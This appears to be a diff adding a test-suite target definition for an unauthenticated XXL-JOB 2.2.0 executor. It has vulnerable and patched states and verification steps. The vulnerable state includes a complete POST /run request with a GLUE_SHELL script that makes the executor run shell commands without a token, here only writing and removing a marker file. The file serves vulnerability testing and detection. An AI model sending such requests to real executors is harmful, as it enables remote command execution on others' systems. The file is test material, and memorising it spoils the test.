@@ -1,0 +1,100 @@
+apiVersion: vulnsuite/v1
+kind: Target
+
+metadata:
+  id: xxl-job-executor-unauthenticated-access
+  summary: >-
+    An XXL-JOB 2.2.0 executor in its shipped configuration: the embedded
+    RESTful API on port 9999 only checks the XXL-JOB-ACCESS-TOKEN header when
+    xxl.job.accessToken is set, and the sample configuration leaves it empty,
+    so any network client can POST a GLUE_SHELL job to /run and the executor
+    runs its script (CWE-306). The patched state starts the same executor
+    with a non-empty access token. Verified benignly by running a job that
+    writes one marker file, which the probe removes together with the job's
+    files.
+  vuln_refs: [VS-MISCONF-XXL-JOB-EXECUTOR-UNAUTH]
+  cwe: [CWE-306]
+  severity: critical
+  class: [misconfig]
+  tags: [xxl-job, executor, unauth, rce, misconfiguration, config-axis, java]
+  references:
+    - https://www.xuxueli.com/xxl-job/
+    - https://github.com/xuxueli/xxl-job/blob/v2.2.0/xxl-job-core/src/main/java/com/xxl/job/core/server/EmbedServer.java
+    - https://github.com/xuxueli/xxl-job/blob/v2.2.0/xxl-job-executor-samples/xxl-job-executor-sample-springboot/src/main/resources/application.properties
+    - https://github.com/xuxueli/xxl-job/issues/2319
+    - https://github.com/vulhub/vulhub/tree/master/xxl-job/unacc
+    - https://cwe.mitre.org/data/definitions/306.html
+  maintainer: ruzfi
+  added: "2026-12-25"
+  fidelity: real
+  detection: scanner
+  detected_by: ["nuclei:xxljob-executor-unauth"]
+  verified_on:
+    date: "2026-12-25"
+    vulnsuite: v0.9.4
+    host: linux/arm64
+    states: [vulnerable, patched]
+
+base:
+  kind: build
+  context: src
+  dockerfile: Dockerfile
+
+service:
+  ports: [ { container: 9999, protocol: http } ]
+  healthcheck:
+    tcp: { port: 9999 }
+    timeout: 120s
+
+states:
+  vulnerable:
+    verify:
+      - http:
+          method: POST
+          path: /beat
+          status: 200
+          body_matches: '^\{"code":200\}$'
+      - http:
+          method: POST
+          path: /run
+          headers: { Content-Type: application/json }
+          body: '{"jobId":71337,"executorHandler":"","executorParams":"","executorBlockStrategy":"SERIAL_EXECUTION","executorTimeout":0,"logId":71337,"logDateTime":1766620800000,"glueType":"GLUE_SHELL","glueSource":"echo vs-xxl-job-$((7*191)) by $(id -un) > /tmp/vs-xxl-job-marker","glueUpdatetime":1766620800000,"broadcastIndex":0,"broadcastTotal":1}'
+          status: 200
+          body_matches: '^\{"code":200\}$'
+      - exec:
+          run: /usr/local/bin/vs-xxl-probe
+          expect_exit: 0
+          timeout: 60
+          stdout_matches: '^client: anonymous\ntarget: non-loopback yes\nbeat: \{"code":200\}\nmarker: vs-xxl-job-1337 by xxl\nscript: stored\nkill: \{"code":200\}\ncleanup: 0 files left\n$'
+  patched:
+    environment:
+      PARAMS: "--xxl.job.accessToken=vs-executor-token-7c41d9"
+    verify:
+      - http:
+          method: POST
+          path: /beat
+          status: 200
+          body_matches: '^\{"code":500,"msg":"The access token is wrong\."\}$'
+      - http:
+          method: POST
+          path: /beat
+          headers: { XXL-JOB-ACCESS-TOKEN: vs-executor-token-7c41d9 }
+          status: 200
+          body_matches: '^\{"code":200\}$'
+      - http:
+          method: POST
+          path: /run
+          headers: { Content-Type: application/json }
+          body: '{"jobId":71337,"executorHandler":"","executorParams":"","executorBlockStrategy":"SERIAL_EXECUTION","executorTimeout":0,"logId":71337,"logDateTime":1766620800000,"glueType":"GLUE_SHELL","glueSource":"echo vs-xxl-job-$((7*191)) by $(id -un) > /tmp/vs-xxl-job-marker","glueUpdatetime":1766620800000,"broadcastIndex":0,"broadcastTotal":1}'
+          status: 200
+          body_matches: '^\{"code":500,"msg":"The access token is wrong\."\}$'
+      - exec:
+          run: /usr/local/bin/vs-xxl-probe
+          expect_exit: 0
+          timeout: 60
+          stdout_matches: '^client: anonymous\ntarget: non-loopback yes\nbeat: \{"code":500,"msg":"The access token is wrong\."\}\nmarker: absent\nscript: none\nkill: \{"code":500,"msg":"The access token is wrong\."\}\ncleanup: 0 files left\n$'
+      - exec:
+          run: /usr/local/bin/vs-xxl-probe vs-executor-token-7c41d9
+          expect_exit: 0
+          timeout: 60
+          stdout_matches: '^client: token\ntarget: non-loopback yes\nbeat: \{"code":200\}\nrun: \{"code":200\}\nmarker: vs-xxl-job-1337 by xxl\nscript: stored\nkill: \{"code":200\}\ncleanup: 0 files left\n$'
